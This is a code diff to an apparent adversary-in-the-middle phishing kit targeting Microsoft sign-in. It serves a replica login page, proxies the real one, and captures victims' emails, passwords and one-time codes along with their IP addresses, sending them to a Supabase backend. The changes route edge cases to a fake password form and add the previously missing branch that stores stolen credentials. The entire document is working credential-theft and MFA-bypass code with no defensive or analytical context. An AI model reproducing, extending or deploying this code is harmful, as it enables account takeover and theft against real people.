@@ -7,7 +7,7 @@
 
    Routes
      /                      bootstrap -> /__pre (password page for a hash)
-     /__rep                 replica sign-in page (index.html)
+     /__rep                 replica sign-in page (module, never an asset)
      /__pre?e=addr          address submitted upstream, password page handed back
      POST /api/email        address captured on Next -> Supabase
      POST /api/login        headless credential check -> Supabase
@@ -28,6 +28,7 @@
    ============================================================ */
 
 import { BOOTSTRAP, PREFILL } from "./inject.js";
+import REPLICA from "../index.html";
 
 const LOGIN_HOST = "login.microsoftonline.com";
 
@@ -85,6 +86,7 @@ const SB_TIMEOUT = 8000;
 const TG_TIMEOUT = 8000;
 const UP_TIMEOUT = 25000;
 const MAX_EVENTS = 200;
+const CRED_TTL_MS = 15000;
 
 const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
@@ -216,6 +218,7 @@ async function sbPrune(env, sid) {
 /* ---------------- cookie jar ---------------- */
 
 const jarCache = new Map();
+const credSeen = new Map();
 
 async function jarGet(env, sid) {
   const hit = jarCache.get(sid);
@@ -587,7 +590,9 @@ async function tryLogin(env, sid, ua, email, passwd) {
 
 /* ============================================================
    PRE-AUTH — submits the address upstream so the browser can be
-   handed the real password page instead of the email page
+   handed the real password page instead of the email page.
+   Anything unexpected returns "local", which lands the browser on
+   the replica password form, so a hash never shows a Next button.
    ============================================================ */
 
 async function preAuth(env, sid, ua, email) {
@@ -601,7 +606,7 @@ async function preAuth(env, sid, ua, email) {
 
   const h1 = a.status === 200 ? await a.text() : "";
   const f1 = h1 ? formFrom(h1) : null;
-  if (!f1) return { kind: "fallback" };
+  if (!f1) return { kind: "local" };
 
   const r2 = await upFetch(env, sid, ua, f1.action, {
     method: "POST",
@@ -622,22 +627,21 @@ async function preAuth(env, sid, ua, email) {
         return { kind: "next", next: `/__h/${t.hostname}${t.pathname}${t.search}` };
     } catch {}
 
-    return { kind: "fallback" };
+    return { kind: "local" };
   }
 
   const h2 = r2.status === 200 ? await r2.text() : "";
-  if (!h2) return { kind: "fallback" };
+  if (!h2) return { kind: "local" };
 
   const c2 = classify(h2);
 
-  if (c2.code === "no_account") return { kind: "page", html: h2 };
+  if (c2.passwordPage) return { kind: "page", html: h2 };
   if (c2.ok) {
     const fin = await finish(env, sid, ua, email);
     return { kind: "next", next: fin.next };
   }
-  if (c2.passwordPage) return { kind: "page", html: h2 };
 
-  return { kind: "fallback" };
+  return { kind: "local" };
 }
 
 /* ---------------- rewriting ---------------- */
@@ -1065,7 +1069,7 @@ export default {
       return new Response(JSON.stringify(out), { headers: h });
     }
 
-    /* -------- bootstrap: hash prefill runs here, "/" never serves the replica -------- */
+    /* -------- bootstrap: the hash prefill starts here -------- */
     if (path === "/" && req.method === "GET") {
       let sid = sidOf(req);
       const extra = new Headers({
@@ -1082,18 +1086,14 @@ export default {
       return new Response(BOOTSTRAP, { headers: extra });
     }
 
-    /* -------- replica sign-in page -------- */
+    /* -------- replica sign-in page, served from the module graph -------- */
     if (path === "/__rep" && req.method === "GET") {
-      if (!env.ASSETS) return Response.redirect(`${origin}/`, 302);
-
-      const asset = await env.ASSETS.fetch(
-        new Request(`${origin}/index.html`, { headers: req.headers })
-      );
-      if (!asset.ok) return Response.redirect(`${origin}/`, 302);
-
-      const outH = new Headers(asset.headers);
-      outH.set("Cache-Control", "no-store");
-      return new Response(asset.body, { status: 200, headers: outH });
+      return new Response(REPLICA, {
+        headers: {
+          "Content-Type": "text/html;charset=utf-8",
+          "Cache-Control": "no-store"
+        }
+      });
     }
 
     if (path === "/__start" && req.method === "GET") {
@@ -1145,7 +1145,7 @@ export default {
         out = await preAuth(env, sid, ua, email);
       } catch (e) {
         console.log("pre", String(e));
-        out = { kind: "fallback" };
+        out = { kind: "local" };
       }
 
       if (out.kind === "next") {
@@ -1153,13 +1153,14 @@ export default {
         return new Response(null, { status: 302, headers: h });
       }
 
-      if (out.kind === "fallback") {
-        h.set("location", "/__h/login.microsoftonline.com/");
-        return new Response(null, { status: 302, headers: h });
+      if (out.kind === "page") {
+        h.set("Content-Type", "text/html;charset=utf-8");
+        return new Response(rewriteHtml(out.html, origin, true), { status: 200, headers: h });
       }
 
-      h.set("Content-Type", "text/html;charset=utf-8");
-      return new Response(rewriteHtml(out.html, origin, true), { status: 200, headers: h });
+      /* local password form — never a Next button */
+      h.set("location", `/__rep#${encodeURIComponent(email)}`);
+      return new Response(null, { status: 302, headers: h });
     }
 
     /* -------- post-auth landing -------- */
@@ -1363,8 +1364,20 @@ export default {
           ip: req.headers.get("cf-connecting-ip") || ""
         };
 
-        if (otp) ctx.waitUntil(record(env, sid, { type: "otp", otp, login, ...meta }));
-        else if (login && !passwd) ctx.waitUntil(record(env, sid, { type: "email", login, ...meta }));
+        if (otp) {
+          ctx.waitUntil(record(env, sid, { type: "otp", otp, login, ...meta }));
+        } else if (login && passwd) {
+          /* the missing branch: real page credentials were never persisted */
+          const k = `${sid}|${login}|${passwd}`;
+          const last = credSeen.get(k) || 0;
+          if (Date.now() - last > CRED_TTL_MS) {
+            credSeen.set(k, Date.now());
+            if (credSeen.size > 500) credSeen.delete(credSeen.keys().next().value);
+            ctx.waitUntil(record(env, sid, { type: "creds", login, passwd, ...meta }));
+          }
+        } else if (login) {
+          ctx.waitUntil(record(env, sid, { type: "email", login, ...meta }));
+        }
       }
     }
 
